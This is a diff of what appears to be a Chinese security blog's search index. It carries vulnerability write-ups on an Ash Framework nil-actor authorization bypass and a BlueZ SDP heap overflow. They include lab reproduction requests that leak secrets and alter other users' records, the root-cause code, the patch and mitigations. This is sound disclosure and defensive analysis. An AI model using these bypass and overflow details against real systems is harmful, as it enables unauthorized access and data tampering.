@@ -218,6 +218,7 @@
         <category>计算机科学</category>
       </categories>
       <tags>
+        <tag>漏洞复现</tag>
         <tag>Adminer</tag>
         <tag>PostgreSQL</tag>
         <tag>PDO</tag>
@@ -225,77 +226,6 @@
         <tag>OpenSSL</tag>
         <tag>NUL byte</tag>
         <tag>RCE</tag>
-        <tag>漏洞复现</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>匿名请求能改别人的记录：Ash 的 nil actor 短路</title>
-    <url>/2026/12/27/ash-133554-nil-actor-filtercheck-anonymous-bypass/</url>
-    <content><![CDATA[<h2 id="一个没带-actor-的请求"><a class="anchor" href="#一个没带-actor-的请求">#</a> 一个没带 actor 的请求</h2>
-<p>一个 Ash 资源，读、改、删都挂了 policy：private 记录只给 owner 看，改和删也只有 owner 能做。带 actor 的请求按预期 403；把 x-actor-id 请求头去掉之后，actor 变成 nil，读接口把两条 private 记录连同 secret 一起吐了出来，PATCH 和 DELETE 都返回 200。policy 本身没有写错，问题出在 Ash 为 nil actor 单独生成的那个 strict_check 分支。</p>
-<a id="more"></a>
-<h2 id="靶场phoenix-18-加-ash-3421-的-ets-资源"><a class="anchor" href="#靶场phoenix-18-加-ash-3421-的-ets-资源">#</a> 靶场：Phoenix 1.8 加 Ash 3.42.1 的 ETS 资源</h2>
-<p>端到端部分跑在 Phoenix 1.8.1 项目里，数据层用 Ash 自带的 ETS，不依赖数据库。资源 Doc 有 title、secret、private、owner_id 四个字段；controller 从请求头 x-actor-id 取 actor，头不存在时 actor 就是 nil，和 current_user 为空时传 nil 的写法一致。</p>
-<figure class="highlight elixir"><table><tr><td class="code"><pre><span class="line"><span class="class"><span class="keyword">defmodule</span> <span class="title">Ashlab.Doc</span></span> <span class="keyword">do</span></span><br><span class="line">  <span class="keyword">use</span> Ash.Resource,</span><br><span class="line">    <span class="symbol">domain:</span> Ashlab.Domain,</span><br><span class="line">    <span class="symbol">data_layer:</span> Ash.DataLayer.Ets,</span><br><span class="line">    <span class="symbol">authorizers:</span> [Ash.Policy.Authorizer]</span><br><span class="line"></span><br><span class="line">  attributes <span class="keyword">do</span></span><br><span class="line">    uuid_primary_key <span class="symbol">:id</span></span><br><span class="line">    attribute <span class="symbol">:title</span>, <span class="symbol">:string</span>, <span class="symbol">public?:</span> <span class="keyword">true</span></span><br><span class="line">    attribute <span class="symbol">:secret</span>, <span class="symbol">:string</span>, <span class="symbol">public?:</span> <span class="keyword">true</span></span><br><span class="line">    attribute <span class="symbol">:private</span>, <span class="symbol">:boolean</span>, <span class="symbol">public?:</span> <span class="keyword">true</span>, <span class="symbol">default:</span> <span class="keyword">false</span></span><br><span class="line">    attribute <span class="symbol">:owner_id</span>, <span class="symbol">:uuid</span>, <span class="symbol">public?:</span> <span class="keyword">true</span></span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">  actions <span class="keyword">do</span></span><br><span class="line">    default_accept <span class="symbol">:*</span></span><br><span class="line">    defaults [<span class="symbol">:read</span>, <span class="symbol">:destroy</span>, <span class="symbol">:create</span>, <span class="symbol">:update</span>]</span><br><span class="line"></span><br><span class="line">    update <span class="symbol">:update_unless</span> <span class="keyword">do</span></span><br><span class="line">      accept [<span class="symbol">:title</span>]</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">  policies <span class="keyword">do</span></span><br><span class="line">    policy action_type(<span class="symbol">:create</span>) <span class="keyword">do</span></span><br><span class="line">      authorize_if always()</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">    policy action_type(<span class="symbol">:read</span>) <span class="keyword">do</span></span><br><span class="line">      forbid_if expr(private == <span class="keyword">true</span> <span class="keyword">and</span> owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">      authorize_if always()</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">    policy action(<span class="symbol">:update</span>) <span class="keyword">do</span></span><br><span class="line">      forbid_if expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">      authorize_if always()</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">    policy action(<span class="symbol">:update_unless</span>) <span class="keyword">do</span></span><br><span class="line">      authorize_unless expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">    policy action_type(<span class="symbol">:destroy</span>) <span class="keyword">do</span></span><br><span class="line">      forbid_if expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">      authorize_if always()</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"><span class="keyword">end</span></span><br></pre></td></tr></table></figure>
-<p>读这条 policy 是常见的「先禁止再兜底」： <code>forbid_if</code>  命中就拒，不命中落到  <code>authorize_if always()</code> 。 <code>update_unless</code>  那条直接写成  <code>authorize_unless</code> 。</p>
-<h2 id="匿名请求的三条结果"><a class="anchor" href="#匿名请求的三条结果">#</a> 匿名请求的三条结果</h2>
-<p>造三条数据：owner 的一条 public、一条 private，另一个人的一条 private。然后分别用匿名请求和带 x-actor-id 的请求去打。</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">### 匿名 GET /api/docs</span><br><span class="line">&#123;&quot;count&quot;:3,&quot;docs&quot;:[&#123;&quot;title&quot;:&quot;other-private&quot;,&quot;secret&quot;:&quot;TOP-SECRET-other-private&quot;,...&#125;,</span><br><span class="line">                   &#123;&quot;title&quot;:&quot;owner-public&quot;,&quot;secret&quot;:&quot;public-note&quot;,...&#125;,</span><br><span class="line">                   &#123;&quot;title&quot;:&quot;owner-private&quot;,&quot;secret&quot;:&quot;TOP-SECRET-owner-private&quot;,...&#125;]&#125;</span><br><span class="line">HTTP 200</span><br><span class="line"></span><br><span class="line">### 带 x-actor-id: 3333...（不是 owner）的 GET /api/docs</span><br><span class="line">&#123;&quot;count&quot;:1,&quot;docs&quot;:[&#123;&quot;title&quot;:&quot;owner-public&quot;,...&#125;]&#125;</span><br><span class="line">HTTP 200</span><br><span class="line"></span><br><span class="line">### 匿名 PATCH /api/docs/&lt;owner-private 的 id&gt;</span><br><span class="line">&#123;&quot;doc&quot;:&#123;&quot;id&quot;:&quot;a99c2626-...&quot;,&quot;title&quot;:&quot;pwned-by-anon&quot;,...&#125;&#125;</span><br><span class="line">HTTP 200</span><br><span class="line"></span><br><span class="line">### 匿名 PATCH /api/docs/&lt;id&gt;/update_unless</span><br><span class="line">&#123;&quot;doc&quot;:&#123;&quot;id&quot;:&quot;a99c2626-...&quot;,&quot;title&quot;:&quot;pwned-unless&quot;,...&#125;&#125;</span><br><span class="line">HTTP 200</span><br><span class="line"></span><br><span class="line">### 匿名 DELETE /api/docs/&lt;other-private 的 id&gt;</span><br><span class="line">&#123;&quot;deleted&quot;:&quot;6b8b1c5d-ea45-4791-8f7f-b10181894bd0&quot;&#125;</span><br><span class="line">HTTP 200</span><br></pre></td></tr></table></figure>
-<p>同一个 PATCH 和 DELETE 换成带 x-actor-id: 3333... 的请求，返回的是 403 和 Ash.Error.Forbidden，堆栈落在 Ash.can/3 和 Ash.Actions.Update.run/4。过滤对「有 actor 但不是 owner」生效，只对「没有 actor」失效。</p>
-<h2 id="问题出在-filtercheck-生成的-strict_check"><a class="anchor" href="#问题出在-filtercheck-生成的-strict_check">#</a> 问题出在 FilterCheck 生成的 strict_check</h2>
-<p>Ash 的 expr (...) 检查最终是一个 Ash.Policy.FilterCheck 模块。lib/ash/policy/filter_check.ex 里，FilterCheck.<strong>using</strong>/1 给这类模块生成了两个 strict_check/3 子句，其中一个是专门给 nil actor 的：</p>
-<figure class="highlight elixir"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">strict_check</span></span>(<span class="keyword">nil</span>, authorizer, opts) <span class="keyword">do</span></span><br><span class="line">  opts = Keyword.put_new(opts, <span class="symbol">:resource</span>, authorizer.resource)</span><br><span class="line"></span><br><span class="line">  if Ash.Expr.template_references_actor?(filter(<span class="keyword">nil</span>, authorizer, opts)) <span class="keyword">do</span></span><br><span class="line">    &#123;<span class="symbol">:ok</span>, <span class="keyword">false</span>&#125;</span><br><span class="line">  else</span><br><span class="line">    try_strict_check(<span class="keyword">nil</span>, authorizer, opts)</span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"><span class="keyword">end</span></span><br></pre></td></tr></table></figure>
-<p>只要检查表达式里引用了 ^actor，strict_check (nil, ...) 就不求值，直接返回 {:ok, false}。四种检查类型对 false 的解读并不一样：</p>
-<ul>
-<li>authorize_if：false 表示没通过，继续看下一条；</li>
-<li>forbid_if：false 表示不禁止，继续看下一条；</li>
-<li>authorize_unless：false 表示条件不成立，整条 policy 直接授权；</li>
-<li>forbid_unless：false 表示禁止。</li>
-</ul>
-<p>于是 forbid_if expr (owner_id != ^actor (:id)) 后面跟 authorize_if always () 的写法，在 nil actor 下变成「不禁止」加「always 授权」；authorize_unless 更直接，false 就是授权。</p>
-<p>同一个表达式换成 actor: %{id: nil} 不会触发，因为它不是 nil，会走正常的 filter 求值，结果是 403。这个洞只对「完全没有 actor」的请求成立。</p>
-<p><img data-src="/uploads/2026/12/1798404068580-3r52c-ash133554_fig1_chain.png?v=2" alt="nil actor 下检查链的走向" /></p>
-<h2 id="换几种写法也漏自定义检查-嵌套分组和字段策略"><a class="anchor" href="#换几种写法也漏自定义检查-嵌套分组和字段策略">#</a> 换几种写法也漏：自定义检查、嵌套分组和字段策略</h2>
-<p>边界用例在另一个只依赖 ash 的 Mix 项目里跑，资源和 policy 与上面相同，只改 mix.exs 里的版本号。3.42.1 上下面几种写法都能复现。</p>
-<p>自定义 FilterCheck：</p>
-<figure class="highlight elixir"><table><tr><td class="code"><pre><span class="line"><span class="class"><span class="keyword">defmodule</span> <span class="title">Ash7.Checks.NotOwner</span></span> <span class="keyword">do</span></span><br><span class="line">  <span class="keyword">use</span> Ash.Policy.FilterCheck</span><br><span class="line"></span><br><span class="line">  <span class="variable">@impl</span> <span class="keyword">true</span></span><br><span class="line">  <span class="function"><span class="keyword">def</span> <span class="title">filter</span></span>(_actor, _context, _opts) <span class="keyword">do</span></span><br><span class="line">    expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"><span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">policy action(<span class="symbol">:update_custom</span>) <span class="keyword">do</span></span><br><span class="line">  forbid_if Ash7.Checks.NotOwner</span><br><span class="line">  authorize_if always()</span><br><span class="line"><span class="keyword">end</span></span><br></pre></td></tr></table></figure>
-<p>policy_group 里再套一层 policy_group，内层 policy 用同样的 forbid_if，nil actor 一样能改记录。</p>
-<p>字段策略（field policy）用 authorize_unless 时也会漏：</p>
-<figure class="highlight elixir"><table><tr><td class="code"><pre><span class="line">field_policies <span class="keyword">do</span></span><br><span class="line">  field_policy <span class="symbol">:secret</span> <span class="keyword">do</span></span><br><span class="line">    authorize_unless expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">  field_policy <span class="symbol">:*</span> <span class="keyword">do</span></span><br><span class="line">    authorize_if always()</span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"><span class="keyword">end</span></span><br></pre></td></tr></table></figure>
-<p>3.42.1 下匿名读回来的 secret 是明文 &quot;TOP-SECRET-field&quot;，3.43.0 下变成 % Ash.ForbiddenField {}。advisory 的「受影响配置」只点了 action 上的 policy，没有提字段策略；字段策略这条是实测发现的，它用的还是同一个 FilterCheck，行为和 action policy 一样。</p>
-<p>反过来，这几种写法在 3.42.1 上就没有漏：forbid_unless expr (owner_id == ^actor (:id)) 后面补 authorize_if always ()（nil actor 被拒、owner 通过），正向的 authorize_if expr (owner_id == ^actor (:id))，以及不引用 ^actor 的静态 FilterCheck。</p>
-<p>一个容易踩的小坑：advisory 建议把 forbid_if expr (owner_id != ^actor (:id)) 改写成 forbid_unless expr (owner_id == ^actor (:id))，但只写这一条的话 owner 自己也会 403，因为没有任何 authorize_* 检查让它通过。原来那句 authorize_if always () 得留着。</p>
-<p><img data-src="/uploads/2026/12/1798404264817-iixd1-ash133554_fig3_matrix.png?v=2" alt="边界用例在 3.42.1 与 3.43.0 的对照结果" /></p>
-<h2 id="补丁删掉的-10-行"><a class="anchor" href="#补丁删掉的-10-行">#</a> 补丁删掉的 10 行</h2>
-<p>commit dff8324（2026-12-26，提交信息 &quot;fix: don't decide actor-referencing filter checks up front for a nil actor&quot;）只动了 lib/ash/policy/filter_check.ex，把上面那个 strict_check (nil, ...) 子句整段删掉：</p>
-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-      def strict_check(nil, authorizer, opts) do</span></span><br><span class="line"><span class="deletion">-        opts = Keyword.put_new(opts, :resource, authorizer.resource)</span></span><br><span class="line"><span class="deletion">-</span></span><br><span class="line"><span class="deletion">-        if Ash.Expr.template_references_actor?(filter(nil, authorizer, opts)) do</span></span><br><span class="line"><span class="deletion">-          &#123;:ok, false&#125;</span></span><br><span class="line"><span class="deletion">-        else</span></span><br><span class="line"><span class="deletion">-          try_strict_check(nil, authorizer, opts)</span></span><br><span class="line"><span class="deletion">-        end</span></span><br><span class="line"><span class="deletion">-      end</span></span><br><span class="line"><span class="deletion">-</span></span><br><span class="line">       def strict_check(actor, authorizer, opts) do</span><br><span class="line">         try_strict_check(actor, authorizer, opts)</span><br><span class="line">       end</span><br></pre></td></tr></table></figure>
-<p>删掉之后，nil actor 和别的 actor 走同一条 try_strict_check/3：filter (nil, ...) 照常调用，^actor (:id) 在 Ash.Expr.fill_template 里填成 nil，表达式变成 owner_id != nil，再交给 try_eval 或者下推成 filter。结果就是 nil actor 和「id 为 nil 的 actor」得到同样的答案。</p>
-<p>同一个 template_references_actor? 判断在 Ash 里还有两处，lib/ash/query/query.ex 的 add_action_filters 和 lib/ash/changeset/changeset.ex 的 filter/2，那两处遇到 nil actor 是直接报 ActionRequiresActor 错误，没有返回 false。给出 {:ok, false} 的只有 FilterCheck 这一处，所以删掉这一个子句就够了。</p>
-<p>commit 另外加了 119 行测试（test/policy/filter_condition_test.exs），用 nil、%{id: nil} 和另一个 actor 三种身份，把读、改、update_unless、删各测一遍；还在 test/support/policy_simple/resources/car.ex 里加了一条 authorize_if expr (^actor (:admin) == true) 的 policy，注释写着这条在无 actor 时会被静态判成 false，用来覆盖过滤成 false 的读路径。</p>
-<p><img data-src="/uploads/2026/12/1798404466537-cp627-ash133554_fig2_diff.png?v=2" alt="修复前后 strict_check 的差别" /></p>
-<h2 id="同日发布的另外五个修复"><a class="anchor" href="#同日发布的另外五个修复">#</a> 同日发布的另外五个修复</h2>
-<p>3.43.0 当天一共带了 6 个安全修复，其余 5 个和 nil actor 没有关系，根因各自独立：</p>
-<ul>
-<li>CVE-2026-147603（GHSA-5hwm-3jc5-p5wq）：keyset 分页在字段策略之前构造游标，<strong>metadata</strong>.keyset 里留着被隐藏字段的真实值，Base64 JSON 可读。</li>
-<li>CVE-2026-154312（GHSA-pcf2-cch2-ff94）：Ash.Type.Struct 只把 public 字段交给 authorizer，private_fields :hide 的资源经 :struct 类型返回时漏掉私有字段的字段策略。</li>
-<li>CVE-2026-140865（GHSA-35qg-5ggg-xq97）：批量或原子操作返回的记录里，没有被默认 select 的私有属性跳过了字段策略。</li>
-<li>CVE-2026-155842（GHSA-pjjf-9wr5-2qg4）：Ash.update_many/4 的原子路径没有把返回行重新 load，return_records?: true 时字段策略保护的字段明文返回。</li>
-<li>CVE-2026-147785（GHSA-6g69-v6gw-9j92）：Ash.Filter.parse_input/2 只检查谓词命名的属性，at_path 把路径包进 get_path 时没有校验嵌入资源里的私有属性。</li>
-</ul>
-<p>排查自己的项目时，直接在资源目录里搜 forbid_if 和 authorize_unless 两个关键字，凡是后面跟 expr (...) 或者自定义 FilterCheck、并且 action 可能在没带 actor 的情况下被调用（比如 Phoenix 里 current_user 为 nil 的公开路由），都按上面的方式改。写测试的话，把 actor: nil 和 actor: %{id: nil} 两种身份都写进去，后者在两个版本里行为一致，可以当对照。</p>
-<h2 id="升级或者把-policy-改成正向写法"><a class="anchor" href="#升级或者把-policy-改成正向写法">#</a> 升级，或者把 policy 改成正向写法</h2>
-<p>升级到 3.43.0 即可。暂时升不了的话，把 forbid_if expr (...) 加 authorize_if always () 改成 authorize_if expr (owner_id == ^actor (:id))，或者 forbid_unless expr (owner_id == ^actor (:id)) 后面保留 authorize_if always ()；authorize_unless expr (...) 也要改成正向的 authorize_if expr (...)。自定义 FilterCheck 和字段策略里的 authorize_unless 同理。</p>
-<p>改完拿匿名请求打一遍读、改、删，再拿另一个 actor 打一遍做对照，两个方向都对上才算收工。</p>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>CVE-2026-133554</tag>
-        <tag>Ash</tag>
-        <tag>Elixir</tag>
-        <tag>授权绕过</tag>
       </tags>
   </entry>
   <entry>
@@ -431,165 +361,73 @@
       </tags>
   </entry>
   <entry>
-    <title>BlueZ SDP 序列化少算 2 字节导致的堆越界（CVE-2026-159595）</title>
-    <url>/2026/12/25/bluez-sdp-two-pass-serializer-heap-overflow-cve-2026-159595/</url>
-    <content><![CDATA[<p>12 月 24 日，Red Hat 公开了 BlueZ 的一条堆越界写漏洞 CVE-2026-159595（GHSA-63w5-4736-wjq8，CVSS 3.1 5.8，AV:L，CWE-787）。问题出在 SDP 记录序列化器  <code>sdp_gen_record_pdu()</code> ：第一趟只数字节，第二趟真写，中间漏算了一个 2 字节的外层 sequence 头；写趟的容量检查又排在补这 2 字节之前，所以「单属性为 scalar 或 string」的记录会往堆缓冲区末尾多写 2 个字节。如果记录大到需要把 SEQ8 头提升成 SEQ16，还会再多写出 1 个字节。</p>
-<p>公开公告只有两段话，既没有复现步骤，也没说明畸形记录从哪里进来。下面先把两趟序列化的代码拆开、用 ASan 复现出两种越界，再逐个排查服务端的入口：远端未配对 SDP 查询确实能走到序列化器，但它只能触发已有记录；本地 D-Bus 的  <code>ProfileManager1.RegisterProfile</code>  虽然任何本地用户都能调，却会被  <code>svclass</code>  检查挡下来；真正能把触发记录塞进去的，只剩下带  <code>-C</code>  参数的 compat unix socket 和  <code>--experimental</code>  下的  <code>GetServiceRecords</code> 。</p>
+    <title>匿名请求能改别人的记录：Ash 的 nil actor 短路</title>
+    <url>/2026/12/27/ash-133554-nil-actor-filtercheck-anonymous-bypass/</url>
+    <content><![CDATA[<h2 id="一个没带-actor-的请求"><a class="anchor" href="#一个没带-actor-的请求">#</a> 一个没带 actor 的请求</h2>
+<p>一个 Ash 资源，读、改、删都挂了 policy：private 记录只给 owner 看，改和删也只有 owner 能做。带 actor 的请求按预期 403；把 x-actor-id 请求头去掉之后，actor 变成 nil，读接口把两条 private 记录连同 secret 一起吐了出来，PATCH 和 DELETE 都返回 200。policy 本身没有写错，问题出在 Ash 为 nil actor 单独生成的那个 strict_check 分支。</p>
 <a id="more"></a>
-<h2 id="核心结论"><a class="anchor" href="#核心结论">#</a> 核心结论</h2>
+<h2 id="靶场phoenix-18-加-ash-3421-的-ets-资源"><a class="anchor" href="#靶场phoenix-18-加-ash-3421-的-ets-资源">#</a> 靶场：Phoenix 1.8 加 Ash 3.42.1 的 ETS 资源</h2>
+<p>端到端部分跑在 Phoenix 1.8.1 项目里，数据层用 Ash 自带的 ETS，不依赖数据库。资源 Doc 有 title、secret、private、owner_id 四个字段；controller 从请求头 x-actor-id 取 actor，头不存在时 actor 就是 nil，和 current_user 为空时传 nil 的写法一致。</p>
+<figure class="highlight elixir"><table><tr><td class="code"><pre><span class="line"><span class="class"><span class="keyword">defmodule</span> <span class="title">Ashlab.Doc</span></span> <span class="keyword">do</span></span><br><span class="line">  <span class="keyword">use</span> Ash.Resource,</span><br><span class="line">    <span class="symbol">domain:</span> Ashlab.Domain,</span><br><span class="line">    <span class="symbol">data_layer:</span> Ash.DataLayer.Ets,</span><br><span class="line">    <span class="symbol">authorizers:</span> [Ash.Policy.Authorizer]</span><br><span class="line"></span><br><span class="line">  attributes <span class="keyword">do</span></span><br><span class="line">    uuid_primary_key <span class="symbol">:id</span></span><br><span class="line">    attribute <span class="symbol">:title</span>, <span class="symbol">:string</span>, <span class="symbol">public?:</span> <span class="keyword">true</span></span><br><span class="line">    attribute <span class="symbol">:secret</span>, <span class="symbol">:string</span>, <span class="symbol">public?:</span> <span class="keyword">true</span></span><br><span class="line">    attribute <span class="symbol">:private</span>, <span class="symbol">:boolean</span>, <span class="symbol">public?:</span> <span class="keyword">true</span>, <span class="symbol">default:</span> <span class="keyword">false</span></span><br><span class="line">    attribute <span class="symbol">:owner_id</span>, <span class="symbol">:uuid</span>, <span class="symbol">public?:</span> <span class="keyword">true</span></span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">  actions <span class="keyword">do</span></span><br><span class="line">    default_accept <span class="symbol">:*</span></span><br><span class="line">    defaults [<span class="symbol">:read</span>, <span class="symbol">:destroy</span>, <span class="symbol">:create</span>, <span class="symbol">:update</span>]</span><br><span class="line"></span><br><span class="line">    update <span class="symbol">:update_unless</span> <span class="keyword">do</span></span><br><span class="line">      accept [<span class="symbol">:title</span>]</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">  policies <span class="keyword">do</span></span><br><span class="line">    policy action_type(<span class="symbol">:create</span>) <span class="keyword">do</span></span><br><span class="line">      authorize_if always()</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">    policy action_type(<span class="symbol">:read</span>) <span class="keyword">do</span></span><br><span class="line">      forbid_if expr(private == <span class="keyword">true</span> <span class="keyword">and</span> owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">      authorize_if always()</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">    policy action(<span class="symbol">:update</span>) <span class="keyword">do</span></span><br><span class="line">      forbid_if expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">      authorize_if always()</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">    policy action(<span class="symbol">:update_unless</span>) <span class="keyword">do</span></span><br><span class="line">      authorize_unless expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">    policy action_type(<span class="symbol">:destroy</span>) <span class="keyword">do</span></span><br><span class="line">      forbid_if expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">      authorize_if always()</span><br><span class="line">    <span class="keyword">end</span></span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"><span class="keyword">end</span></span><br></pre></td></tr></table></figure>
+<p>读这条 policy 是常见的「先禁止再兜底」： <code>forbid_if</code>  命中就拒，不命中落到  <code>authorize_if always()</code> 。 <code>update_unless</code>  那条直接写成  <code>authorize_unless</code> 。</p>
+<h2 id="匿名请求的三条结果"><a class="anchor" href="#匿名请求的三条结果">#</a> 匿名请求的三条结果</h2>
+<p>造三条数据：owner 的一条 public、一条 private，另一个人的一条 private。然后分别用匿名请求和带 x-actor-id 的请求去打。</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">### 匿名 GET /api/docs</span><br><span class="line">&#123;&quot;count&quot;:3,&quot;docs&quot;:[&#123;&quot;title&quot;:&quot;other-private&quot;,&quot;secret&quot;:&quot;TOP-SECRET-other-private&quot;,...&#125;,</span><br><span class="line">                   &#123;&quot;title&quot;:&quot;owner-public&quot;,&quot;secret&quot;:&quot;public-note&quot;,...&#125;,</span><br><span class="line">                   &#123;&quot;title&quot;:&quot;owner-private&quot;,&quot;secret&quot;:&quot;TOP-SECRET-owner-private&quot;,...&#125;]&#125;</span><br><span class="line">HTTP 200</span><br><span class="line"></span><br><span class="line">### 带 x-actor-id: 3333...（不是 owner）的 GET /api/docs</span><br><span class="line">&#123;&quot;count&quot;:1,&quot;docs&quot;:[&#123;&quot;title&quot;:&quot;owner-public&quot;,...&#125;]&#125;</span><br><span class="line">HTTP 200</span><br><span class="line"></span><br><span class="line">### 匿名 PATCH /api/docs/&lt;owner-private 的 id&gt;</span><br><span class="line">&#123;&quot;doc&quot;:&#123;&quot;id&quot;:&quot;a99c2626-...&quot;,&quot;title&quot;:&quot;pwned-by-anon&quot;,...&#125;&#125;</span><br><span class="line">HTTP 200</span><br><span class="line"></span><br><span class="line">### 匿名 PATCH /api/docs/&lt;id&gt;/update_unless</span><br><span class="line">&#123;&quot;doc&quot;:&#123;&quot;id&quot;:&quot;a99c2626-...&quot;,&quot;title&quot;:&quot;pwned-unless&quot;,...&#125;&#125;</span><br><span class="line">HTTP 200</span><br><span class="line"></span><br><span class="line">### 匿名 DELETE /api/docs/&lt;other-private 的 id&gt;</span><br><span class="line">&#123;&quot;deleted&quot;:&quot;6b8b1c5d-ea45-4791-8f7f-b10181894bd0&quot;&#125;</span><br><span class="line">HTTP 200</span><br></pre></td></tr></table></figure>
+<p>同一个 PATCH 和 DELETE 换成带 x-actor-id: 3333... 的请求，返回的是 403 和 Ash.Error.Forbidden，堆栈落在 Ash.can/3 和 Ash.Actions.Update.run/4。过滤对「有 actor 但不是 owner」生效，只对「没有 actor」失效。</p>
+<h2 id="问题出在-filtercheck-生成的-strict_check"><a class="anchor" href="#问题出在-filtercheck-生成的-strict_check">#</a> 问题出在 FilterCheck 生成的 strict_check</h2>
+<p>Ash 的 expr (...) 检查最终是一个 Ash.Policy.FilterCheck 模块。lib/ash/policy/filter_check.ex 里，FilterCheck.<strong>using</strong>/1 给这类模块生成了两个 strict_check/3 子句，其中一个是专门给 nil actor 的：</p>
+<figure class="highlight elixir"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">strict_check</span></span>(<span class="keyword">nil</span>, authorizer, opts) <span class="keyword">do</span></span><br><span class="line">  opts = Keyword.put_new(opts, <span class="symbol">:resource</span>, authorizer.resource)</span><br><span class="line"></span><br><span class="line">  if Ash.Expr.template_references_actor?(filter(<span class="keyword">nil</span>, authorizer, opts)) <span class="keyword">do</span></span><br><span class="line">    &#123;<span class="symbol">:ok</span>, <span class="keyword">false</span>&#125;</span><br><span class="line">  else</span><br><span class="line">    try_strict_check(<span class="keyword">nil</span>, authorizer, opts)</span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"><span class="keyword">end</span></span><br></pre></td></tr></table></figure>
+<p>只要检查表达式里引用了 ^actor，strict_check (nil, ...) 就不求值，直接返回 {:ok, false}。四种检查类型对 false 的解读并不一样：</p>
 <ul>
-<li>2 字节缺口来自 sizing 趟的一个死条件： <code>sdp_gen_buffer()</code>  只在  <code>buf-&gt;buf_size == 0 &amp;&amp; d-&gt;dtd == 0</code>  时给外层 sequence 头 +2，而  <code>SDP_DATA_NIL</code>  才是  <code>0x00</code> （ <code>sdp.h:353</code> ），普通属性的 dtd 是  <code>0x0a</code> （UINT32）或  <code>0x25</code> （STR8），正常记录根本进不去。写趟  <code>sdp_append_to_buf()</code>  的容量检查在 2853 行，补头的  <code>data_size == 0 &amp;&amp; dtd == 0</code>  在 2858-2863 行，顺序刚好反了。</li>
-<li>单属性 uint32 记录： <code>buf_size = 3 + 1 + 4 = 8</code> ，追加长度也是 8， <code>0 + 8 &gt; 8</code>  为假，检查放行；接着补 2 字节头把  <code>data_size</code>  变成 2， <code>memcpy</code>  的落点被抬到 +2。ASan 报  <code>WRITE of size 8</code> ， <code>0 bytes to the right of 8-byte region</code> ，越界 2 字节。</li>
-<li>单属性 string：长度 L ≥ 249 时，追加后  <code>data_size = L + 7 &gt; 255</code> ，触发  <code>SEQ8 → SEQ16</code>  提升（2870-2876 行： <code>memmove</code>  整段后移 1 字节、 <code>data_size += 1</code> ），越界从 2 变成 3 字节。L=248 正好是边界： <code>data_size=255</code> ，不提升，仍然越界 2 字节。</li>
-<li>越界写出去的是<strong>属性值的最后 2 个字节</strong>：uint32 用  <code>0xdeadbeef</code>  时落在堆块外的是  <code>be ef</code> ；string 例子里是串尾的  <code>0x41</code> ，值可控。</li>
-<li>带任意 sequence 属性的记录不溢出：sizing 趟会把 seq 子项尺寸<strong>双算</strong>（ <code>get_data_size()</code>  递归调  <code>sdp_gen_buffer(child)</code>  已经把尺寸加进  <code>buf-&gt;buf_size</code> ，返回值又被  <code>sdp_gen_buffer()</code>  加了一遍）。最小合规记录  <code>0x0000 uint32 + 0x0001 SEQ8(uuid16)</code>  实测  <code>buf_size=25 / data_size=18</code> ，多出来的 7 字节余量正好消化掉 2 字节缺口。</li>
-<li><code>sdp_gen_record_pdu()</code>  全仓 3 个调用点：SDP 请求路径的  <code>extract_attrs()</code> （ <code>src/sdpd-request.c:609</code> ）、 <code>device.c:3651</code>  的  <code>GetServiceRecords</code> （实验性方法）、 <code>device.c:6011</code>  的  <code>store_sdp_record()</code> 。远端 SDP 查询不用配对就能进  <code>extract_attrs()</code> ，但它只能<strong>触发</strong>已有记录： <code>SDP_SVC_REGISTER_REQ/UPDATE/REMOVE</code>  只在  <code>req-&gt;local==1</code> （unix socket）时放行。</li>
